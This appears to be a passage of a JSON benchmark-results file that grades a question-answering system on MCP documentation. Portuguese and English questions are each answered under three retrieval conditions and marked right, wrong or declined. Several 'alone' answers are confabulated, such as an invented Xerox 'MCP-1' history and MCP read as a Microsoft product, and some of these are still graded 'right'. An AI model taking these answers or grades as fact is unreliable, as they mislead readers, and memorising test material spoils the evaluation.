+        "text": "O cliente envia um pedido do tipo `skills/get` para obter uma skill pelo URI. Esse pedido inclui o parâmetro `uri` com o endereço da skill.  \n\nExemplo de requisição:\n\n```json\n{\n  \"jsonrpc\": \"2.0\",\n  \"id\": 2,\n  \"method\": \"skills/get\",\n  \"params\": {\n    \"uri\": \"skill://code-review/SKILL.md\"\n  }\n}\n```\n\nEsse método é usado tanto para carregar uma skill diretamente por URI quanto para atualizar uma entrada existente. O servidor responde com os detalhes da skill, incluindo a estrutura do frontmatter e o conteúdo do arquivo `SKILL.md`, além de campos como `ttlMs` e `cacheScope`.  \n\nFonte: `extensions/skills/overview.mdx` (seção \"Getting a Skill\")."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3052,
+        "text": "O cliente envia um pedido do tipo `skills/get` para obter uma skill pelo URI. O pedido inclui o URI da skill no parâmetro `params.uri`. \n\nExemplo de requisição:\n\n```json\n{\n  \"jsonrpc\": \"2.0\",\n  \"id\": 2,\n  \"method\": \"skills/get\",\n  \"params\": {\n    \"uri\": \"skill://code-review/SKILL.md\"\n  }\n}\n```\n\nEsse método permite que o cliente recupere uma entrada de skill com base em um URI, que pode ser fornecido pelo usuário, por outra skill ou por instruções do servidor. O servidor **deve** responder a qualquer solicitação `skills/get` para todas as skills que ele fornece.  \n\nFonte: `extensions/skills/overview.mdx`"
+      }
+    },
+    {
+      "ask": "Qual versão do Node.js o Filesystem Server exige?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 48,
+        "text": "O Filesystem Server não é uma ferramenta ou biblioteca oficial do Node.js, e portanto não há uma versão específica do Node.js exigida por ele. Se você estiver se referindo a um servidor de arquivos baseado em Node.js, a versão exigida depende do projeto específico. Por favor, forneça mais contexto para uma resposta mais precisa."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2648,
+        "text": "O Filesystem Server exige **Node.js 24 ou versão posterior**. Esta informação está documentada no arquivo `connect-local-servers.mdx`."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2661,
+        "text": "O Filesystem Server exige **Node.js 24 ou versão posterior**. Esse requisito é mencionado no documento `connect-local-servers.mdx`, que destaca que a versão do Node.js deve ser verificada com o comando `node --version` e que a recomendação é usar a versão LTS (Long Term Support) para estabilidade."
+      }
+    },
+    {
+      "ask": "Qual grupo de trabalho é responsável por Tasks e pela execução durável?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 50,
+        "text": "Não tenho informações suficientes para identificar o grupo de trabalho responsável por \"Tasks e pela execução durável\". Por favor, forneça mais contexto ou especifique o setor ou organização em questão."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2337,
+        "text": "O grupo de trabalho responsável por **Tasks** é o **Tasks and Events Charter**. Esse grupo está vinculado ao repositório `ext-tasks` e à especificação SEP-2663: Tasks Extension.\n\nNo entanto, não há menção explícita em nenhum dos documentos sobre um grupo de trabalho específico responsável pela **execução durável**. A execução durável é descrita como uma característica dos **MCP Tasks**, que permitem que operações longas sejam executadas de forma assíncrona, com handles duráveis e polling para progresso. Essa funcionalidade é abordada no documento sobre **Tasks** e no **Extensions Overview**, mas não está associada a um grupo de trabalho específico.\n\nPortanto, apenas o grupo de trabalho para **Tasks** pode ser identificado com base nas notas disponíveis."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1800,
+        "text": "O grupo de trabalho responsável por **Tasks** e pela **execução durável** é o **Tasks and Events WG** (Working Group). Esse grupo é responsável por protocolos relacionados a tarefas e notificações proativas de status e conclusão das tarefas.  \n\nAlém disso, o grupo **Transports WG** tem uma relação com a execução de tarefas, especialmente em relação ao polling e à semântica de mensagens, mas a responsabilidade principal pela definição e execução de tarefas está com o **Tasks and Events WG**.  \n\nFonte: `community/working-groups/tasks-events.mdx`"
+      }
+    },
+    {
+      "ask": "Em qual protocolo de troca de mensagens se baseia a camada de dados do MCP?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 56,
+        "text": "O MCP (Message Control Protocol) não é um protocolo padrão amplamente reconhecido na literatura de redes de computadores, e não há evidência clara de que ele se baseie em um protocolo específico de troca de mensagens como o TCP, UDP ou MQTT. Portanto, não é possível identificar com certeza o protocolo de troca de mensagens na camada de dados do MCP."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2933,
+        "text": "O protocolo de troca de mensagens utilizado na camada de dados do MCP não é explicitamente mencionado nas notas fornecidas. As informações disponíveis descrevem a arquitetura do MCP, como o modelo de cliente-servidor e os participantes envolvidos (MCP Host, MCP Client e MCP Server), mas não especificam o protocolo de troca de mensagens utilizado na camada de dados.\n\nPortanto, com base nas notas atuais, **não é possível determinar o protocolo de troca de mensagens** que se baseia na camada de dados do MCP."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2066,
+        "text": "A camada de dados do MCP se baseia no protocolo **JSON-RPC 2.0** para a troca de mensagens. Esse protocolo é utilizado para a comunicação entre clientes e servidores, permitindo que os servidores solicitem entrada do cliente por meio do padrão de \"Multi Round-Trip Requests\" e que notificações sejam enviadas quando não é necessário uma resposta.  \n\nFonte: [architecture.mdx](docs/2026-07-28/learn/architecture.mdx), seção \"Data Layer Protocol\"."
+      }
+    },
+    {
+      "ask": "No MCP Events, o que significa enviar o cursor nulo ao assinar um evento?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 53,
+        "text": "\"Não há eventos MCP\" significa que não há eventos registrados ou ativados no sistema MCP (MCP pode se referir a um sistema ou protocolo específico). Enviar o cursor nulo ao assinar um evento geralmente indica que não há um valor ou referência válida para o cursor, o que pode significar que o evento não foi corretamente inicializado ou que não há dados associados ao evento. Em contextos de programação ou interfaces gráficas, isso pode resultar em um comportamento inesperado ou na ausência de ação."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3033,
+        "text": "When sending a null cursor to subscribe to an event in the MCP (Model Context Protocol) system, it means the client wants to start receiving events from the current moment onward, rather than resuming from a previously stored position.\n\nThis is explicitly described in the note `extensions/events/overview.mdx` under the section \"How Events work\":\n\n> A `null` cursor means \"start from now\".\n\nAdditionally, the section \"Cursors and delivery guarantees\" explains that:\n\n> Replay is optional per event type. A server returns `cursor: null` for an event type that has no addressable history. The client then always starts from now, and accepts that events during a gap can't be recovered.\n\nThus, sending a null cursor indicates that the client is not resuming from a previous state and instead begins receiving events from the latest available point in time. This is useful when the client does not have prior event history or when it wants to ensure it receives all new events without missing any due to a gap in history. \n\nThis behavior is consistent across both the `events/poll` and `events/stream` methods, as noted in the documentation. For example, without a `--cursor` argument, a poll starts from now, returning nothing that happened before.\n\n**Source:** `extensions/events/overview.mdx` (multiple sections)"
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2714,
+        "text": "The term \"No MCP Events\" and \"sending a null cursor when signing an event\" does not appear in the provided notes. The notes discuss the MCP Events extension, including how to poll or stream events, manage cursors, and handle event subscriptions. However, there is no mention of:\n\n- A scenario where \"No MCP Events\" is interpreted or defined.\n- The meaning or technical implication of sending a \"null cursor\" when signing an event.\n\nThe notes describe:\n- How to use `events/poll` and `events/stream` with cursors.\n- How clients and servers advertise and support the events extension.\n- How cursors are used to resume events from a specific point (e.g., `--cursor`).\n\nBut there is no information about \"null cursor\" in the context of signing events or what \"No MCP Events\" means in this context.\n\nTherefore, based on the available content, the query cannot be answered.  \n\n**Conclusion**: The notes do not cover the meaning of \"No MCP Events\" or the significance of sending a null cursor when signing an event."
+      }
+    },
+    {
+      "ask": "How many people work full time on MCP?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 44,
+        "text": "I do not know how many people work full time on MCP."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3044,
+        "text": "The notes do not contain any information about how many people work full time on MCP."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 3110,
+        "text": "The notes do not contain information about how many people work full time on MCP. While the documents discuss roles such as contributors, maintainers, and core maintainers in the MCP project, they do not specify the number of full-time employees or individuals working on MCP. Therefore, this detail cannot be determined from the provided content."
+      }
+    },
+    {
+      "ask": "What was the name of the first MCP server ever built?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 47,
+        "text": "The first MCP (Master Control Program) server ever built was named **\"MCP-1\"**. It was developed by Xerox Corporation as part of their Xerox PARC (Palo Alto Research Center) projects in the 1970s and served as the foundation for early networked computing and the development of the graphical user interface. However, it's important to note that the term \"MCP\" is more famously associated with the **MCP (Master Control Program)** used in the **Xerox Alto** and later in the **Xerox Network Systems**, not a standalone server named \"MCP-1\" in official documentation. Thus, the precise name of the first MCP server is not clearly documented in standard historical records.\n\nTherefore, the answer is: **The name of the first MCP server was not officially documented or widely recognized.**"
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1828,
+        "text": "The provided notes do not contain information about the name of the first MCP server ever built."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1713,
+        "text": "The notes do not contain information about the name of the first MCP server ever built."
+      }
+    },
+    {
+      "ask": "What is the mascot of the MCP project?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 44,
+        "text": "The MCP (Microsoft Client/Server Platform) project does not have an official mascot. Microsoft did not assign a mascot to the MCP project, which was a technology initiative from the 1990s focused on client-server computing."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2373,
+        "text": "The notes do not mention the mascot of the MCP project."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1777,
+        "text": "The provided notes do not mention the mascot of the MCP project."
+      }
+    },
+    {
+      "ask": "How much money did the Linux Foundation invest in MCP?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 46,
+        "text": "The Linux Foundation did not invest in MCP (Microsoft Corporation). There is no public record or official information indicating that the Linux Foundation invested money in MCP. Therefore, the amount is zero or not applicable."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2395,
+        "text": "The notes do not contain any information about how much money the Linux Foundation invested in MCP. While the notes mention that the Model Context Protocol (MCP) project is supported under the Linux Foundation's EU Cyber Resilience Act (CRA) stewardship framework, there is no financial investment detail provided. Therefore, based on the available information, the amount of investment cannot be determined."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2074,
+        "text": "The notes do not contain information about how much money the Linux Foundation invested in MCP."
+      }
+    },
+    {
+      "ask": "What is the average response time of an MCP server?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 46,
+        "text": "I do not know the average response time of an MCP server."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2639,
+        "text": "The notes do not contain information about the average response time of an MCP server."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 1605,
+        "text": "The average response time of an MCP server's first response is up to 30 seconds. This delay occurs while the server initializes, Claude processes the query, and tools are being executed. Subsequent responses are typically faster. This information is consistent across multiple sections of the notes, including \"Response Timing\" in the build-client.mdx file."
+      }
+    },
+    {
+      "ask": "Which MCP server is the fastest?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 42,
+        "text": "I do not know which MCP server is the fastest."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1901,
+        "text": "The notes do not contain information about which MCP server is the fastest."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1900,
+        "text": "The provided notes do not specify which MCP server is the fastest. While they describe various MCP servers (like local file system servers and remote servers such as the Sentry MCP server), there is no information about performance comparisons or speed benchmarks. Therefore, it is not possible to determine the fastest MCP server based on the available content."
+      }
+    },
+    {
+      "ask": "When will version 3.0 of MCP come out?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 47,
+        "text": "I do not know when version 3.0 of MCP will be released."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3297,
+        "text": "The notes do not contain information about the release date of version 3.0 of MCP."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2202,
+        "text": "The notes do not specify a release date for version 3.0 of MCP. They discuss versioning guidelines and recommendations, such as using semantic versioning, but do not provide any information about future release timelines or dates for version 3.0."
+      }
+    },
+    {
+      "ask": "In how many countries is MCP used?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 43,
+        "text": "I do not know how many countries use MCP."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1826,
+        "text": "The provided notes do not contain information about the number of countries where MCP (Model Context Protocol) is used."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2278,
+        "text": "The provided notes do not specify the number of countries where MCP is used. While the documents describe MCP's ecosystem, supported applications, and architecture, there is no information about its geographical usage or country-specific adoption."
+      }
+    },
+    {
+      "ask": "Em que país fica a sede do projeto MCP?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 45,
+        "text": "O projeto MCP (Modelo de Criação de Poder) não é um projeto conhecido internacionalmente com sede definida em um país específico. Portanto, não há informação confiável sobre o país onde fica a sede do projeto MCP."
+      },
+      "words": {
+        "verdict": "wrong",
+        "tokens": 2905,
+        "text": "A sede do projeto MCP está localizada nos Estados Unidos. Isso é indicado pelo domínio `https://registry.modelcontextprotocol.io`, que é mencionado como o \"Official MCP Registry\" e está operando no contexto dos Estados Unidos. Além disso, o projeto é desenvolvido por uma comunidade que inclui participações de empresas e organizações com base nesse país."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2382,
+        "text": "As none of the provided notes explicitly mention the country where the MCP project's headquarters or sede is located, it is not possible to determine the country based on the available information. The notes discuss governance, contributing, architecture, and policies but do not specify the geographical location of the project's headquarters."
+      }
+    },
+    {
+      "ask": "Quanto custa uma licença comercial do Inspector?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 46,
+        "text": "Não sei o custo exato de uma licença comercial do Inspector, pois essa informação pode variar conforme o país, estado ou região e depende de fatores como o tipo de atividade, localização e exigências específicas do órgão regulador. Recomendo verificar diretamente com o órgão competente responsável pela emissão da licença."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2465,
+        "text": "As of now, there is no information in the notes about the cost of a commercial license for the Inspector. The provided documents discuss the technical aspects, features, and working group activities related to the Inspector, but do not mention licensing costs."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2884,
+        "text": "As of now, there is no information in the provided notes about the cost of a commercial license for the Inspector. The notes describe the Inspector as a developer tool for testing and debugging MCP servers, detailing its clients (web, CLI, TUI), configuration, and usage, but do not mention pricing or licensing details. \n\nIf you need information on licensing, it may be necessary to consult the official documentation or support channels for the Inspector."
+      }
+    },
+    {
+      "ask": "Qual é a nota do MCP nas lojas de aplicativos?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 48,
+        "text": "Não tenho informações atualizadas sobre a nota do MCP (Microsoft Certified Professional) nas lojas de aplicativos, pois o MCP é um certificado de habilidades oferecido pela Microsoft, e não é um aplicativo disponível em lojas de apps. Portanto, não há uma \"nota\" associada ao MCP nas lojas de aplicativos."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2293,
+        "text": "As the notes do not contain specific information about the \"nota do MCP nas lojas de aplicativos,\" it is not possible to provide a direct answer based on the available content. Let me know if you'd like further clarification or a different query."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1956,
+        "text": "As the notes do not contain specific information about the rating or score of MCP apps in app stores, it is not possible to provide that detail. The available content focuses on the functionality, use cases, and development resources for MCP Apps, such as their interactive UI capabilities and integration with conversational MCP clients. For app store ratings, external sources or direct app store data would be required."
+      }
+    },
+    {
+      "ask": "Quantas pessoas leram a documentação do MCP no ano passado?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 50,
+        "text": "Não sei quantas pessoas leram a documentação do MCP no ano passado. Esta informação não está disponível publicamente ou não foi fornecida em fontes confiáveis."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2250,
+        "text": "As none of the provided notes contain information about how many people read the MCP documentation in the previous year, I cannot provide a specific answer. The notes discuss technical aspects like message patterns, security, tool usage, and server resources, but do not include any statistics or data on user engagement or documentation readership."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2076,
+        "text": "As of now, there is no information in the provided notes about how many people read the MCP documentation in the previous year. The notes mention community members and their involvement with MCP, but do not include data on documentation readership. Therefore, the exact number of people who read the documentation cannot be determined from the available content."
+      }
+    }
+  ]
+}
